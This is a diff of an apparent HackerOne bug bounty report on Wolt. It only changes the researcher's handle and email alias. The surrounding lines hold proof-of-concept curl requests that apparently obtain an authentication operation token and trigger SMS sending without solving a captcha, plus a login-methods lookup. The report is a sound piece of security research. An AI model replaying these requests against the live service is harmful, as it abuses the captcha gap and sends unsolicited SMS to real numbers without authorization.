@@ -1,7 +1,7 @@
 # Wolt Bug Bounty — Master Report
 **Program**: Wolt (HackerOne)
-**Handle**: goodgoodnobad
-**Research Header**: `X-HackerOne-Research: goodgoodnobad`
+**Handle**: paul_white
+**Research Header**: `X-HackerOne-Research: paul_white`
 **Started**: 2026-12-14
 **Status**: ACTIVE — Reconnaissance + initial findings
 
@@ -12,7 +12,7 @@
 - Test user_id: `670fa3e9ead6e49d65cc3614`
 - Test venue_id: `670e7897e3c56dcc5b5a0989`
 - Test venue URL: `https://wolt.com/en/fin/helsinki/venue/test-670e7897e3c56dcc5b5a0989-sh0p`
-- H1 email alias: `goodgoodnobad@wearehackerone.com`
+- H1 email alias: `paul_white@wearehackerone.com`
 - **IN SCOPE**: Authentication bypasses, IDOR with proven impact, broken access control, SSRF, injection attacks, business logic flaws
 - **OUT OF SCOPE**: Rate limit bypass, brute force, mass account creation, email bombing, enumeration, missing headers/cookies, CORS without impact
 
@@ -130,7 +130,7 @@ The authentication flow is designed as:
 # Step 1: Get operation_token without solving captcha
 OP_RESP=$(curl -s --cacert /root/.ccr/ca-bundle.crt \
   -X POST \
-  -H "X-HackerOne-Research: goodgoodnobad" \
+  -H "X-HackerOne-Research: paul_white" \
   -H "Origin: https://wolt.com" \
   -H "Content-Type: application/json" \
   -d '{"phone_number":"+358501234567","operation":"start_phone_number_authentication"}' \
@@ -143,7 +143,7 @@ OP_TOKEN=$(echo $OP_RESP | python3 -c "import sys,json; print(json.load(sys.stdi
 # Step 2: Trigger SMS without valid captcha response
 curl -s --cacert /root/.ccr/ca-bundle.crt \
   -X POST \
-  -H "X-HackerOne-Research: goodgoodnobad" \
+  -H "X-HackerOne-Research: paul_white" \
   -H "Origin: https://wolt.com" \
   -H "Content-Type: application/json" \
   -d "{\"phone_number\":\"+358501234567\",\"operation_token\":\"${OP_TOKEN}\"}" \
@@ -176,7 +176,7 @@ curl -s --cacert /root/.ccr/ca-bundle.crt \
 ```bash
 curl -s --cacert /root/.ccr/ca-bundle.crt \
   -X POST \
-  -H "X-HackerOne-Research: goodgoodnobad" \
+  -H "X-HackerOne-Research: paul_white" \
   -H "Origin: https://wolt.com" \
   -H "Content-Type: application/json" \
   -d '{"phone_number":"+358501234567","operation":"create_user"}' \
@@ -336,7 +336,7 @@ GET https://beta.wolt.com/.well-known/assetlinks.json → HTTP 200
 # Step 1: Get operation_token
 LM_TOKEN=$(curl -s --cacert /root/.ccr/ca-bundle.crt \
   -X POST \
-  -H "X-HackerOne-Research: goodgoodnobad" \
+  -H "X-HackerOne-Research: paul_white" \
   -H "Origin: https://wolt.com" \
   -H "Content-Type: application/json" \
   -d '{"phone_number":"+358501234567","operation":"consumer_sms_login_methods"}' \
@@ -346,7 +346,7 @@ LM_TOKEN=$(curl -s --cacert /root/.ccr/ca-bundle.crt \
 # Step 2: Call login-methods (device_token MUST be exactly 32 chars)
 curl -s --cacert /root/.ccr/ca-bundle.crt \
   -X POST \
-  -H "X-HackerOne-Research: goodgoodnobad" \
+  -H "X-HackerOne-Research: paul_white" \
   -H "Origin: https://wolt.com" \
   -H "Content-Type: application/json" \
   -d "{\"phone_number\":\"+358501234567\",\"operation_token\":\"${LM_TOKEN}\",\"device_token\":\"a1b2c3d4e5f67890a1b2c3d4e5f67890\"}" \
